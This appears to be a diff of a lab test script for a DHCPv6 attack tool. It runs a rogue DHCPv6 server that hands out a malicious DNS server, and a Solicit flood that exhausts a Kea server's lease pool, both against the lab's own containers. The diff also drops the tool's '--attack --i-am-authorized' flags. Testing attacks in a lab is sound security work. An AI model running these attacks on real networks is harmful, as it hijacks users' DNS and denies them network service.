@@ -83,7 +83,7 @@ victim_clean
 # reactive module does not answer). kea stays UP throughout - the rogue wins on merit.
 echo "== dhcpv6-rogue-server (reactive MITM; rogue DNS ${ROGUE_DNS}, pref 255) =="
 onsh attacker 'pkill -9 -f ptjanus6 2>/dev/null'; sleep 1
-onbg attacker sh -c "$PT dhcpv6 rogue-server -i eth1 --attack --i-am-authorized \
+onbg attacker sh -c "$PT dhcpv6 rogue-server -i eth1 \
    --target ${SUBNET}::/64 --dns ${ROGUE_DNS} --offer ${ROGUE_OFFER} --preference 255 \
    --timeout 30 -c 0 > /tmp/rogue.log 2>&1"
 sleep 3
@@ -114,7 +114,7 @@ echo "== dhcpv6-starvation (flood Solicits, --num 64 x3 > pool of 32) =="
 kea_start   # fresh, empty pool
 BEFORE=$(kea_leases)
 echo "  kea committed leases BEFORE flood: ${BEFORE}"
-onsh attacker "$PT dhcpv6 starvation -i eth1 --attack --i-am-authorized \
+onsh attacker "$PT dhcpv6 starvation -i eth1 \
    --target ${SUBNET}::/64 --num 64 -c 3 2>&1 | grep -E 'attack:' | sed 's/^/    /'"
 sleep 2
 AFTER=$(kea_leases)
